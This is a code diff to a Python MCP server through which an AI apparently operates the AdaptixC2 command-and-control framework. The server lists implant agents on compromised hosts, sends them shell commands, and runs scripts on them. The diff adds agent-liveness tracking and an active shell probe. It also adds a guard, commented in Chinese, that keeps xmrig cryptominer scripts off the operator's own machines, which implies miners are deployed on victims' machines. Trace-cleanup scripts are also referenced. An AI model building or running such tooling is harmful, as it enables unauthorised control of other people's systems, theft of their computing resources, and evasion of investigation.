@@ -117,6 +117,7 @@ password = os.environ.get("ADAPTIX_PASSWORD", "claude")
 endpoint = os.environ.get("ADAPTIX_ENDPOINT", "127.0.0.1:4321/endpoint")
 auth_token = ""
 live_agents = {}  # agent_id -> agent info dict
+_sync_ready = threading.Event()  # set by TYPE_SYNC_FINISH after the first presync
 global_ws = None
 # Per-agent command capture. Console packets carry a_id, so output from one
 # agent can never be appended to another agent's in-flight command.
@@ -210,12 +211,72 @@ TYPE_CHAT_MESSAGE = 0x18
 
 ######################### Websocket
 
+_DEAD_MARKS = ("Disconnect", "Terminated")
+
+
+def _mark_agent_alive(agent_id, output):
+    """A command that came back proves the session is reachable.
+
+    A gopher's Mark can lag behind a reconnect (INIT_PACK clears it without a
+    broadcast to every session), so real command output is stronger evidence
+    than Mark for liveness display.
+    """
+    if not output:
+        return
+    head = output[:200]
+    if head.startswith("Error:") or "Timeout" in head:
+        return
+    info = live_agents.get(agent_id)
+    if info is None:
+        return
+    info["last_cmd"] = time.time()
+    if info.get("async") is False:
+        info["connected"] = True
+
+
+def _apply_agent_update(msg):
+    """Merge a TYPE_AGENT_UPDATE (0x42) packet into the cached agent state.
+
+    Gopher agents hold a long-lived main connection; the teamserver only ticks
+    Async beacon agents, so a gopher's last_tick is NOT a heartbeat. Its Mark
+    is the connection state instead: INIT_PACK clears it when the agent
+    attaches, the listener sets "Disconnect" when the main connection dies,
+    and Terminated is sticky.
+    """
+    aid = msg.get("a_id", "")
+    info = live_agents.get(aid)
+    if info is None:
+        return
+    if "a_mark" in msg:
+        mark = msg.get("a_mark") or ""
+        info["mark"] = mark
+        if not info.get("async"):
+            if mark == "":
+                info["connected"] = True
+                info["last_tick"] = time.time()
+            elif mark in _DEAD_MARKS:
+                info["connected"] = False
+                info["last_tick"] = time.time()
+    for src, dst in (
+        ("a_listener", "listener"),
+        ("a_external_ip", "external_ip"),
+        ("a_internal_ip", "internal_ip"),
+        ("a_sleep", "sleep"),
+    ):
+        if src in msg:
+            info[dst] = msg[src]
+
 
 def on_message(ws, message):
     # custom_log("--- on message")
     # custom_log(message)
     cur_msg = json.loads(message.decode())
     # custom_log(f"msgid : {cur_msg["type"] }")
+    if cur_msg["type"] == TYPE_SYNC_FINISH:
+        # The initial presync (all agents) ends here; get_live_beacons waits
+        # for this instead of racing a freshly spawned MCP server.
+        _sync_ready.set()
+
     if cur_msg["type"] == TYPE_AGENT_REG:
         name = cur_msg.get("agent", "")
         groups = cur_msg.get("groups", [])
@@ -230,6 +291,8 @@ def on_message(ws, message):
 
     if cur_msg["type"] == TYPE_AGENT_NEW:
         aid = cur_msg.get("a_id", "")
+        mark = cur_msg.get("a_mark") or ""
+        is_async = bool(cur_msg.get("a_async", False))
         live_agents[aid] = {
             "id": aid,
             "name": cur_msg.get("a_name", ""),
@@ -244,9 +307,15 @@ def on_message(ws, message):
             "external_ip": cur_msg.get("a_external_ip", ""),
             "elevated": cur_msg.get("a_elevated", False),
             "sleep": cur_msg.get("a_sleep", 0) or 0,
-            "async": bool(cur_msg.get("a_async", False)),
+            "async": is_async,
+            "mark": mark,
+            "connected": mark not in ("Disconnect", "Terminated"),
             "last_tick": cur_msg.get("a_last_tick") or time.time(),
+            "last_cmd": 0,
         }
+
+    if cur_msg["type"] == TYPE_AGENT_UPDATE:
+        _apply_agent_update(cur_msg)
 
     if cur_msg["type"] == TYPE_AGENT_TICK:
         for aid in cur_msg.get("a_id", []):
@@ -429,7 +498,9 @@ def send_command_raw(agent_id: str, cmdline: str):
         if err:
             _wait_capture(agent_id, 0)
             return err
-        return _wait_capture(agent_id, _command_timeout())
+        out = _wait_capture(agent_id, _command_timeout())
+        _mark_agent_alive(agent_id, out)
+        return out
     finally:
         lock.release()
 
@@ -457,7 +528,9 @@ def send_command_execute(agent_id: str, cmdline: str, args: dict):
         if err:
             _wait_capture(agent_id, 0)
             return err
-        return _wait_capture(agent_id, _command_timeout())
+        out = _wait_capture(agent_id, _command_timeout())
+        _mark_agent_alive(agent_id, out)
+        return out
     finally:
         lock.release()
 
@@ -468,7 +541,23 @@ agent_commands = {}  # agent_name -> list of command groups
 
 
 def _agent_stale(info, now=None):
-    """Mirror the GUI health check: no tick longer than the allowed window."""
+    """Decide whether an agent should be hidden by get_live_beacons.
+
+    Async beacons (HTTP/DNS/...) are ticked by the teamserver and go stale when
+    the tick is older than max(300s, sleep*2+40s). Gopher agents keep a
+    persistent main connection and are never ticked: their Mark tracks that
+    connection ("" attached, "Disconnect"/"Terminated" down), so last_tick only
+    records the last command/disconnect and must not drive this decision.
+    """
+    mark = info.get("mark") or ""
+    if mark == "Terminated":
+        return True
+    if not info.get("async"):
+        if "connected" in info:
+            return not info["connected"]
+        return mark in _DEAD_MARKS
+    if mark == "Disconnect":
+        return True
     last = info.get("last_tick")
     if not last:
         return True
@@ -485,17 +574,39 @@ def _agent_stale(info, now=None):
 
 
 @server.tool()
-def get_live_beacons(include_stale: bool = False):
+def get_live_beacons(include_stale: bool = False, probe: bool = False):
     """Return live agent sessions (beacons and gophers) with their details.
-    Agents whose last tick is older than max(300s, sleep*2+40s) are hidden by
-    default; pass include_stale=True to list them with a [STALE] marker."""
+
+    Async beacon agents older than max(300s, sleep*2+40s) since their last tick
+    are hidden by default. Gopher agents are connection-tracked: they stay
+    visible while their main session is attached (conn=up) even though the
+    teamserver does not tick them; last_tick for a gopher is only its last
+    command or disconnect. Pass include_stale=True to also list down/stale
+    agents with a [STALE] marker.
+
+    probe=True actively runs 'shell echo __probe__' on up to 8 gophers whose
+    Mark says down; a reply flips them to conn=up and refreshes last_cmd."""
+    # A freshly spawned MCP server may answer this call before the websocket
+    # presync lands; wait once for TYPE_SYNC_FINISH instead of returning empty.
+    if not live_agents and not _sync_ready.is_set():
+        _sync_ready.wait(5)
     if not live_agents:
         return "No live agents."
     os_map = {0: "unknown", 1: "Windows", 2: "Linux", 3: "macOS"}
     lines = []
     hidden = 0
     now = time.time()
+    probed = 0
     for aid, info in live_agents.items():
+        if probe and probed < 8 and info.get("async") is False and not info.get("connected"):
+            probed += 1
+            try:
+                out = send_command_raw(aid, "shell echo __probe__")
+            except Exception:
+                out = ""
+            if "__probe__" in (out or ""):
+                info["connected"] = True
+                info["last_cmd"] = time.time()
         stale = _agent_stale(info, now)
         if stale and not include_stale:
             hidden += 1
@@ -507,13 +618,24 @@ def get_live_beacons(include_stale: bool = False):
         os_name = os_map.get(info.get("os", 0), "unknown")
         elevated = "*" if info.get("elevated") else ""
         last_tick = info.get("last_tick")
-        seen = "?" if not last_tick else "%ds ago" % int(max(0, now - float(last_tick)))
+        conn = ""
+        if info.get("async") is False:
+            last_cmd = float(info.get("last_cmd") or 0)
+            if info.get("connected"):
+                conn = " conn=up"
+            elif last_cmd and (now - last_cmd) < 300:
+                conn = " conn=up(cmd %ds)" % int(now - last_cmd)
+            else:
+                conn = " conn=down"
+            stamp = ("last_cmd=%ds ago" % int(now - last_cmd)) if last_cmd else "last_cmd=none"
+        else:
+            stamp = "last_tick=%s" % ("?" if not last_tick else "%ds ago" % int(max(0, now - float(last_tick))))
         lines.append(
             f"  {aid} | {info.get('name','')} | {info.get('computer','')}"
             f"\\{info.get('username','')}{elevated} | {os_name} {info.get('arch','')}"
             f" | {info.get('process','')} ({info.get('pid','')})"
             f" | {info.get('internal_ip','')} | listener={info.get('listener','')}"
-            f" | last_tick={seen}{tag}"
+            f" | {stamp}{conn}{tag}"
         )
     if not lines:
         return "No live agents. (%d stale agent(s) hidden; use include_stale=True)" % hidden
@@ -2330,6 +2452,21 @@ def script_run(agent_id: str, script_id: str, args: str = ""):
     must be a Linux/macOS agent. Scripts marked destructive (cleanup_persistence,
     cleanup_traces) remove artifacts on the target and should be used with care."""
     arg_list = [a for a in args.split(" ") if a] if args else []
+
+    # 己方资产白名单（唯一来源 /opt/own_assets.json）：xmrig* 脚本永不下发到我方机器。
+    # 校验放在服务端（MCP）而不是脚本正文里 —— 脚本会落地到目标机，写 IP 名单等于泄露。
+    if script_id.startswith("xmrig"):
+        _info = live_agents.get(agent_id) or {}
+        _ips = {str(_info.get("external_ip") or "").strip(),
+                str(_info.get("internal_ip") or "").strip()}
+        try:
+            with open("/opt/own_assets.json", encoding="utf-8") as _fh:
+                _own = set(json.load(_fh).get("ips") or [])
+        except Exception:
+            _own = set()
+        if _ips & _own:
+            return ("Refused: agent %s (%s) is an own asset; script '%s' is blocked "
+                    "(own-asset whitelist)." % (agent_id, _info.get("external_ip", "?"), script_id))
 
     r = requests.post(f"https://{endpoint}/automation/scripts/run",
         headers=_api_headers(),
